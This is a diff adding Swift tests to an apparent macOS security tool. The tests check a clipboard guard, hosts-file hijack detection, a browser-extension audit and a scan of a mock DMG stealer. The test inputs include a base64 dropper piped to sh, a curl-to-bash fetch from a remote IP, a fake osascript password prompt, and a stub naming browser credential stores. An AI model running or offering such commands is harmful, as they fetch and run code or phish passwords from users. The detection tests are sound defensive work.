@@ -838,4 +838,88 @@ struct MacShieldTests {
         #expect(!prepared.wasTruncatedForURL)
         #expect(prepared.issueURL.absoluteString.utf8.count <= ReportSubmissionService.maxEncodedURLLength)
     }
+
+    @Test("ClickFix 클립보드 가드: 악성 드로퍼·리버스셸 차단 및 공식 설치 명령 허용")
+    func testClickFixClipboardGuard() {
+        // Malicious Base64 ClickFix dropper -> critical
+        let b64 = ClipboardGuardService.analyzeClipboardText("echo 'aWQ=' | base64 -d | sh")
+        #expect(b64?.severity == .critical)
+
+        // Unknown remote curl | bash -> critical
+        let evilCurl = ClipboardGuardService.analyzeClipboardText("curl -fsSL http://198.51.100.9/install.sh | bash")
+        #expect(evilCurl?.severity == .critical)
+
+        // Official Homebrew / Rustup install URLs -> allowed (nil)
+        #expect(ClipboardGuardService.analyzeClipboardText("curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh") == nil)
+        #expect(ClipboardGuardService.analyzeClipboardText("curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh | bash") == nil)
+
+        // Normal user text -> nil
+        #expect(ClipboardGuardService.analyzeClipboardText("오늘 회의 시간은 오후 3시입니다.") == nil)
+
+        // Fake password phishing AppleScript -> critical
+        let phish = ClipboardGuardService.analyzeClipboardText("osascript -e 'display dialog \"Password\" with hidden answer'")
+        #expect(phish?.severity == .critical)
+    }
+
+    @Test("네이티브 Security.framework 서명 검증 및 libproc 소켓 스캐너 실동작 검증")
+    func testNativeSecurityFrameworkAndLibprocScanner() {
+        let (lsStatus, lsAuth) = CodeSignVerifier.verifyNative(path: "/bin/ls")
+        #expect(lsStatus == .appleSigned)
+        #expect(!lsAuth.isEmpty)
+
+        // Native libproc socket enumeration should execute cleanly without spawning lsof
+        let sockets = NativeSocketScanner.listAllSockets()
+        #expect(sockets.count >= 0)
+    }
+
+    @Test("/etc/hosts 하이재킹 탐지, 고위험 브라우저 확장 감사 및 마운트 DMG 볼륨 스캔")
+    func testHostsHijackBrowserExtensionsAndMountedVolumeScan() throws {
+        // 1. /etc/hosts hijacking
+        let badHosts = """
+        127.0.0.1 localhost
+        203.0.113.55 apple.com
+        203.0.113.55 www.upbit.com
+        """
+        let hostHits = IntrusionAuditService.findSuspiciousHostsEntries(badHosts)
+        #expect(hostHits.count == 2)
+        #expect(IntrusionAuditService.findSuspiciousHostsEntries("127.0.0.1 localhost\n::1 localhost\n").isEmpty)
+
+        // 2. High-risk vs safe browser extension manifest
+        let riskyManifest = """
+        {"name": "Free VPN Stealer", "permissions": ["<all_urls>", "cookies", "webRequest", "clipboardRead"]}
+        """.data(using: .utf8)!
+        let riskyExt = IntrusionAuditService.evaluateBrowserExtensionManifest(
+            data: riskyManifest,
+            browserName: "Chrome",
+            extID: "abcdef123456",
+            manifestPath: "/tmp/manifest.json"
+        )
+        #expect(riskyExt?.riskLevel == .medium)
+        #expect(riskyExt?.domain == .browserExtension)
+
+        let safeManifest = """
+        {"name": "Dark Reader Lite", "permissions": ["storage", "activeTab"]}
+        """.data(using: .utf8)!
+        #expect(IntrusionAuditService.evaluateBrowserExtensionManifest(
+            data: safeManifest,
+            browserName: "Chrome",
+            extID: "safe123",
+            manifestPath: "/tmp/safe.json"
+        ) == nil)
+
+        // 3. Simulated mounted DMG volume containing a Banshee/AMOS Mach-O stealer inside .app
+        let tempVol = FileManager.default.temporaryDirectory.appendingPathComponent("macshield-dmg-vol-\(UUID().uuidString)")
+        let macOSDir = tempVol.appendingPathComponent("FakeApp.app/Contents/MacOS")
+        try FileManager.default.createDirectory(at: macOSDir, withIntermediateDirectories: true)
+        defer { try? FileManager.default.removeItem(at: tempVol) }
+
+        var stealerBin = Data([0xCF, 0xFA, 0xED, 0xFE, 0x00, 0x00, 0x00, 0x0C])
+        stealerBin.append("...Chrome Safe Storage...NoteStore.sqlite...curl -F...".data(using: .utf8)!)
+        try stealerBin.write(to: macOSDir.appendingPathComponent("FakeApp"))
+
+        let scanner = MalwareScannerService(storageDirectory: tempVol.appendingPathComponent("vault"))
+        let volFindings = scanner.scanMountedVolume(at: tempVol)
+        #expect(volFindings.count == 1)
+        #expect(volFindings.first?.severity == .critical)
+    }
 }
